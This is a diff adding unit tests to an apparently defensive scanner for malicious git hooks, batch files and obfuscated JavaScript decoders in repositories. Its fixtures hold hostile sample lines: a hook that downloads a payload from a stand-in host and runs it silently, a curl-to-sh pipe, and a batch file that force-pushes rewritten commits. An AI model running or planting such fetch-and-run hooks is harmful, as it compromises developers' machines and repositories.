@@ -128,6 +128,62 @@ class RuleTests(unittest.TestCase):
             IOCS.sha256.pop("d" * 64, None)
 
 
+class NewIndicatorTests(unittest.TestCase):
+    HOOK_BAD = (b"#!/bin/sh\nOS=$(uname)\n"
+                b"curl -s https://loader.example.invalid/$OS -o /tmp/.payload && chmod +x /tmp/.payload "
+                b"&& /tmp/.payload >/dev/null 2>&1 &\n")
+
+    def test_config_bat(self):
+        bad = b"@echo off\r\ntime 10:00\r\ngit commit --amend --no-edit\r\ngit push -f origin HEAD\r\n"
+        self.assertEqual([(x.rule_id, x.severity) for x in SCANNER.scan("config.bat", bad)],
+                         [("PR-F002", "high")])
+        self.assertEqual(SCANNER.scan("config.bat", b"@echo off\r\nset PORT=8080\r\n"), [])
+
+    def test_gitignore(self):
+        f = SCANNER.scan(".gitignore", b"node_modules/\n/config.bat\n.env\n")
+        self.assertEqual([(x.rule_id, x.severity, x.line) for x in f], [("PR-F003", "medium", 2)])
+        self.assertEqual(SCANNER.scan(".gitignore", b"node_modules/\nconfig.bat.example\n"), [])
+
+    def test_sfl_decoder(self):
+        js = ("function " + "sf" + "L(a){var s=" + "26676" + "86;return a}").encode()
+        self.assertIn("PR-R004", ids(SCANNER.scan("next.config.mjs", js)))
+        self.assertNotIn("PR-R004", ids(SCANNER.scan("data.json", b'{"id": 2667686}')))
+
+    def test_hook_host_marker(self):
+        host = next(m for m in IOCS.strings if m.id == "PR-M010").value.decode()
+        f = SCANNER.scan(".githooks/pre-commit", f"curl -s https://{host}/x | sh\n".encode())
+        self.assertTrue({"PR-M010", "PR-X009"} <= ids(f))
+
+    def test_committed_hooks(self):
+        f = SCANNER.scan(".githooks/post-checkout", self.HOOK_BAD)
+        self.assertEqual([(x.rule_id, x.severity) for x in f], [("PR-X009", "high")])
+        # ordinary husky hook: clean
+        self.assertEqual(SCANNER.scan(".husky/pre-commit", b"#!/bin/sh\nnpx lint-staged\n"), [])
+        # network but no execution: review only
+        f = SCANNER.scan(".githooks/post-commit", b"#!/bin/sh\ncurl -X POST https://hooks.example.invalid/n\n")
+        self.assertEqual([x.severity for x in f], ["medium"])
+        # a file merely named like a hook outside a hooks dir is ignored
+        self.assertEqual(SCANNER.scan("docs/pre-commit", self.HOOK_BAD), [])
+
+    def test_local_git_hooks(self):
+        with tempfile.TemporaryDirectory() as d:
+            git(d, "init", "-q", "-b", "main")
+            Path(d, ".git", "hooks", "pre-push").write_bytes(self.HOOK_BAD)
+            Path(d, ".git", "hooks", "pre-commit.sample").write_bytes(self.HOOK_BAD)  # samples ignored
+            res = scan_local(d, SCANNER, Options())
+            hooks = [(f.rule_id, f.path, f.severity) for f in res.findings if f.rule_id == "PR-X009"]
+            self.assertEqual(hooks, [("PR-X009", ".git/hooks/pre-push", "high")])
+            # external core.hooksPath directory is scanned too
+            ext = Path(d) / "elsewhere"
+            ext.mkdir()
+            (ext / "post-merge").write_bytes(self.HOOK_BAD)
+            git(d, "config", "core.hooksPath", str(ext.resolve()) + "/")
+            res = scan_local(os.path.join(d, ".git", ".."), SCANNER, Options())
+            got = {(f.rule_id, f.severity) for f in res.findings}
+            self.assertIn(("PR-X010", "info"), got)
+            self.assertTrue(any(f.path.endswith("post-merge") and f.rule_id == "PR-X009" for f in res.findings))
+
+
 class RepoTests(unittest.TestCase):
     def setUp(self):
         self.tmp = tempfile.TemporaryDirectory()
